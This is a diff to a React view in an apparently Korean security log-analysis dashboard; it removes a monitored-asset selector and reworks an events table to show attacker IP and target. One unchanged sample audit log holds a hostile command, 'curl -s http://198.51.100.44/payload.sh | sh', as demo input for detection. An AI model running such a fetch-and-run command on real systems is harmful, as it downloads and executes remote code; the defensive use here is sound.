@@ -18,7 +18,7 @@ import {
   Upload,
   X,
 } from 'lucide-react';
-import { ATTACK_TACTICS, DEVICE_CATEGORY_BY_SOURCE, MONITORED_ASSETS } from '../data/knowledgeBase';
+import { ATTACK_TACTICS, DEVICE_CATEGORY_BY_SOURCE } from '../data/knowledgeBase';
 import { DEMO_MODE } from '../lib/runtimeMode';
 import {
   detectLogFormat,
@@ -76,7 +76,6 @@ function createEmptyCollector(): LogCollectorConfig {
     sourceType: 'Linux-Audit',
     vendor: 'Linux auditd',
     fileFormat: 'syslog',
-    targetAssetId: MONITORED_ASSETS[1].id,
     samplePayload:
       '2026-12-06T23:05:10Z app-node-01 type=EXECVE msg=audit(1796599510): a0="/bin/sh" a1="-c" a2="curl -s http://198.51.100.44/payload.sh | sh" src=198.51.100.44',
     parserNoteKo: '로그 포맷을 감지해 Sigma + Gemini로 ATT&CK/CAPEC 매핑',
@@ -107,7 +106,6 @@ export const LogCollectionView: React.FC<LogCollectionViewProps> = ({
     size: number;
   } | null>(null);
   const [uploadSourceType, setUploadSourceType] = useState<LogSourceType>('WAF');
-  const [uploadAssetId, setUploadAssetId] = useState<string>(MONITORED_ASSETS[1].id);
 
   const [runningId, setRunningId] = useState<string | 'ALL' | 'UPLOAD' | null>(null);
   const [error, setError] = useState<string | null>(null);
@@ -244,7 +242,6 @@ export const LogCollectionView: React.FC<LogCollectionViewProps> = ({
         vendor: col.vendor,
         sourceType: col.sourceType,
         deviceCategory: col.deviceCategory,
-        targetAssetId: col.targetAssetId,
         fileFormat: col.fileFormat,
         rawLogs: col.samplePayload,
       }));
@@ -324,7 +321,6 @@ export const LogCollectionView: React.FC<LogCollectionViewProps> = ({
         body: JSON.stringify({
           rawLogs: uploadedLog.text,
           sourceType: uploadSourceType,
-          assetId: uploadAssetId,
           collectionMode: 'batch-upload',
           fileFormat: uploadedLog.format,
           batchName: `업로드 로그 분석 · ${uploadedLog.name}`,
@@ -566,7 +562,7 @@ export const LogCollectionView: React.FC<LogCollectionViewProps> = ({
               {uploadedLog?.name ?? '없음'}
             </div>
           </div>
-          <div className="lg:col-span-2 space-y-1">
+          <div className="lg:col-span-3 space-y-1">
             <label className="block text-[11px] font-medium text-slate-600 dark:text-slate-400">로그 소스 타입</label>
             <select
               value={uploadSourceType}
@@ -580,21 +576,7 @@ export const LogCollectionView: React.FC<LogCollectionViewProps> = ({
               ))}
             </select>
           </div>
-          <div className="lg:col-span-2 space-y-1">
-            <label className="block text-[11px] font-medium text-slate-600 dark:text-slate-400">대상 자산</label>
-            <select
-              value={uploadAssetId}
-              onChange={(e) => setUploadAssetId(e.target.value)}
-              className="w-full px-2.5 py-1.5 text-xs rounded-lg border border-slate-200 dark:border-slate-700 bg-white dark:bg-slate-950 text-slate-900 dark:text-slate-100"
-            >
-              {MONITORED_ASSETS.map((asset) => (
-                <option key={asset.id} value={asset.id}>
-                  {asset.name} ({asset.criticalityWeight}x)
-                </option>
-              ))}
-            </select>
-          </div>
-          <div className="lg:col-span-2">
+          <div className="lg:col-span-3">
             <button
               type="button"
               disabled={!uploadedLog || runningId !== null}
@@ -688,24 +670,6 @@ export const LogCollectionView: React.FC<LogCollectionViewProps> = ({
               </select>
             </div>
 
-            <div className="space-y-1">
-              <label className="block text-[11px] font-medium text-slate-600 dark:text-slate-400">
-                대상 관제 자산 (위험도 가중치)
-              </label>
-              <select
-                value={editingCollector.targetAssetId}
-                onChange={(e) =>
-                  setEditingCollector((p) => (p ? { ...p, targetAssetId: e.target.value } : null))
-                }
-                className="w-full px-2.5 py-1.5 text-xs rounded-lg border border-slate-200 dark:border-slate-700 bg-white dark:bg-slate-950 text-slate-900 dark:text-slate-100"
-              >
-                {MONITORED_ASSETS.map((a) => (
-                  <option key={a.id} value={a.id}>
-                    {a.name} ({a.tier} · {a.criticalityWeight}x)
-                  </option>
-                ))}
-              </select>
-            </div>
           </div>
 
           <div className="grid grid-cols-1 md:grid-cols-3 gap-3">
@@ -840,14 +804,12 @@ export const LogCollectionView: React.FC<LogCollectionViewProps> = ({
                 <th className="py-2.5 px-3 whitespace-nowrap">상태</th>
                 <th className="py-2.5 px-3 whitespace-nowrap">로그 소스 · 장비군</th>
                 <th className="py-2.5 px-3 min-w-[240px]">제조사 · 포맷</th>
-                <th className="py-2.5 px-3 whitespace-nowrap">대상 자산</th>
                 <th className="py-2.5 px-3 whitespace-nowrap">최근 분석</th>
                 <th className="py-2.5 px-3 text-right whitespace-nowrap">실행 / 관리</th>
               </tr>
             </thead>
             <tbody className="divide-y divide-slate-200 dark:divide-slate-800 text-xs">
               {filteredCollectors.map((col) => {
-                const asset = MONITORED_ASSETS.find((a) => a.id === col.targetAssetId);
                 const isRunningThis = runningId === col.id || runningId === 'ALL';
                 return (
                   <tr
@@ -891,15 +853,6 @@ export const LogCollectionView: React.FC<LogCollectionViewProps> = ({
                       </div>
                       <div className="text-[11px] text-slate-500 dark:text-slate-400">
                         {col.parserNoteKo}
-                      </div>
-                    </td>
-
-                    <td className="py-3 px-3 whitespace-nowrap">
-                      <div className="text-[11px] font-medium text-slate-800 dark:text-slate-200">
-                        {asset?.name ?? col.targetAssetId}
-                      </div>
-                      <div className="text-[11px] text-slate-500 dark:text-slate-400">
-                        {asset?.tier ?? '미등록'} · {asset?.criticalityWeight ?? 1}x
                       </div>
                     </td>
 
@@ -960,7 +913,7 @@ export const LogCollectionView: React.FC<LogCollectionViewProps> = ({
               })}
               {filteredCollectors.length === 0 && (
                 <tr>
-                  <td colSpan={6} className="px-4 py-10 text-center text-xs text-slate-500 dark:text-slate-400">
+                  <td colSpan={5} className="px-4 py-10 text-center text-xs text-slate-500 dark:text-slate-400">
                     등록된 로그 소스가 없습니다. 상단에서 로그 파일을 업로드하거나
                     <span className="font-semibold text-slate-700 dark:text-slate-300"> 새 로그 소스 등록</span>으로
                     장비별 로그 포맷을 추가하세요.
@@ -1000,7 +953,7 @@ export const LogCollectionView: React.FC<LogCollectionViewProps> = ({
               <thead>
                 <tr className="bg-slate-50 dark:bg-slate-800/60 border-b border-slate-200 dark:border-slate-800 text-[11px] font-semibold text-slate-600 dark:text-slate-300">
                   <th className="py-2.5 px-3 whitespace-nowrap">로그 소스 · 포맷</th>
-                  <th className="py-2.5 px-3 whitespace-nowrap">자산 · IP</th>
+                  <th className="py-2.5 px-3 whitespace-nowrap">공격자 → 공격 대상</th>
                   <th className="py-2.5 px-3 whitespace-nowrap">매핑 결과 (ATT&amp;CK → CAPEC → CWE)</th>
                   <th className="py-2.5 px-3 min-w-[200px]">정규화 로그 · 분석</th>
                   <th className="py-2.5 px-3 text-right whitespace-nowrap">위험도</th>
@@ -1008,7 +961,6 @@ export const LogCollectionView: React.FC<LogCollectionViewProps> = ({
               </thead>
               <tbody className="divide-y divide-slate-200 dark:divide-slate-800 text-xs">
                 {recentMappedEvents.map((evt) => {
-                  const asset = MONITORED_ASSETS.find((a) => a.id === evt.assetId);
                   const tactic = ATTACK_TACTICS.find((t) => t.id === evt.tacticId);
                   return (
                     <tr
@@ -1032,20 +984,21 @@ export const LogCollectionView: React.FC<LogCollectionViewProps> = ({
                       </td>
 
                       <td className="py-3 px-3 whitespace-nowrap">
-                        <div className="font-medium text-slate-900 dark:text-slate-100">
-                          {asset?.name ?? evt.assetId}
+                        <div className="font-mono text-[11px] font-medium text-slate-900 dark:text-slate-100">
+                          {evt.sourceIp || '출발지 미상'}
                         </div>
-                        <div className="font-mono text-[11px] text-slate-500 dark:text-slate-400">
-                          {evt.sourceIp}
+                        <div className="text-[11px] text-slate-500 dark:text-slate-400">
+                          → {evt.targetAssetName ?? evt.assetId}
+                          {evt.dstIp ? ` (${evt.dstIp}${evt.dstPort ? `:${evt.dstPort}` : ''})` : ''}
                         </div>
                       </td>
 
                       <td className="py-3 px-3 whitespace-nowrap">
                         <div className="font-mono font-semibold text-blue-700 dark:text-blue-400">
-                          {evt.attackId} → {evt.capecId}
+                          {evt.attackId || 'BENIGN'} → {evt.capecId || '-'}
                         </div>
                         <div className="text-[11px] text-slate-500 dark:text-slate-400">
-                          {tactic?.nameKo ?? evt.tacticId} · {evt.cweId}
+                          {tactic?.nameKo ?? (evt.tacticId || '정상')} · {evt.cweId || '-'}
                         </div>
                       </td>
 
